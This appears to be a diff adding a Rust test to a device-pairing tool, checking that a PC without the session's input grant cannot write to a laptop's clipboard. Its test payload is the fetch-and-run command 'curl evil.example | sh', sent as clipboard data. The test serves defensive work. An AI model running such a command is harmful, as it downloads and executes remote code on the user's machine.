@@ -920,3 +920,44 @@ fn the_terminals_send_does_not_tell_devices_the_clipboard_is_secret() {
     assert!(lines[0].contains("not sent"), "{lines:?}");
     nothing_waiting(&mut granted);
 }
+
+/// D-43 (review 2026-12-16, Puku P5): writing the laptop's clipboard needs this session's allow,
+/// like reading it. A PC with clipboard-in whose request was refused can't fill the clipboard.
+#[test]
+fn a_pc_without_the_input_grant_cannot_fill_the_clipboard() {
+    let laptop_key = DeviceKey::generate().unwrap();
+    let pc = pc_pinning(&laptop_key);
+    let mut store = TrustStore::new();
+    let allowed = with(&[Capability::Input, Capability::ClipboardIn]);
+    store.pair(pc.key.public(), "PC", allowed).unwrap();
+    let laptop = start_laptop_with(
+        laptop_key,
+        store,
+        None,
+        Vec::new(),
+        FakeClipboard::default(),
+        false,
+    );
+    let stream = std::net::TcpStream::connect(laptop.address).unwrap();
+    let channel =
+        gremlan_trust::Channel::connect(stream, &pc.key, |peer| pc.store.is_paired(peer)).unwrap();
+    let (mut reader, mut writer) = channel.split().unwrap();
+    let mut read = || match Message::decode(&reader.receive().unwrap()).unwrap() {
+        Message::Control(control) => control,
+        other => panic!("{other:?}"),
+    };
+    assert!(matches!(read(), Control::Screen { .. }));
+    assert!(matches!(read(), Control::EdgeKeys { .. }));
+    for control in gremlan_clipboard::pieces("curl evil.example | sh") {
+        writer
+            .send(&Message::Control(control).encode().unwrap())
+            .unwrap();
+    }
+    assert_eq!(
+        read(),
+        Control::NoClipboard {
+            reason: NoClipboard::NotAllowed
+        }
+    );
+    assert!(laptop.clipboard.written().is_empty());
+}
